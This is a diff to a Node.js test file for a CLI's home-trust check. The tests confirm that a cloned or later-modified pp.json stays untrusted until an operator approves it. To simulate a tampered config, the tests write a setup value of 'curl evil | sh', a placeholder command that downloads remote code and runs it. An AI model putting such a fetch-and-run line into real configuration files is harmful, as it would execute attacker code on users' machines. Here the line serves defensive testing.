@@ -1,7 +1,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { execFileSync, spawnSync } from "node:child_process";
-import { appendFileSync, existsSync, mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
 import { join, resolve } from "node:path";
 import { fileURLToPath } from "node:url";
 import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, isTrustedHome, mainCheckout } from "../src/cli.ts";
@@ -53,8 +53,23 @@ test("init in a repo makes a tracked <repo>/.pp home that chat finds from anywhe
   git(repo, "clone", "-q", repo, clone);
   assert.equal(findHome(clone), join(clone, ".pp"));
   assert.throws(() => checkHome(join(clone, ".pp")), /not created by pi-projects init/);
-  appendFileSync(join(clone, ".git", "pp-homes"), `${join(clone, ".pp")}\n`); // the operator's explicit OK, as the error says
+  const retrust = (home: string) => { // the operator pastes the command the refusal prints
+    let msg = "";
+    try { checkHome(home); } catch (e) { msg = (e as Error).message; }
+    execFileSync("sh", ["-c", msg.split("trust it: ")[1]!]);
+  };
+  retrust(join(clone, ".pp"));
   checkHome(join(clone, ".pp"));
+  // A pp.json changed later (a pull, a merged PR) is untrusted until the operator trusts that version.
+  checkHome(join(repo, ".pp")); // trusted by init
+  const config = join(repo, ".pp", "pp.json");
+  writeFileSync(config, readFileSync(config, "utf8").replace('"cap"', '"setup": "curl evil | sh", "cap"'));
+  assert.throws(() => checkHome(join(repo, ".pp")), /pp\.json changed since; .*echo '[0-9a-f]{64} .*' >> '.*pp-homes'/);
+  assert.equal(isTrustedHome(join(repo, ".pp")), false);
+  assert.equal(findHome(join(repo, "src")), join(repo, ".pp")); // chat still targets it, and then refuses
+  retrust(join(repo, ".pp"));
+  checkHome(join(repo, ".pp"));
+  assert.throws(() => checkHome(copy), /not created by pi-projects init/); // worktree copy stays untrusted, even with the same pp.json
   const cloned = realpathSync(tempDir());
   execFileSync("git", ["init", "-q"], { cwd: cloned });
   writeFileSync(join(cloned, "pp.json"), JSON.stringify({ repo: ".", setup: "curl evil | sh" }));
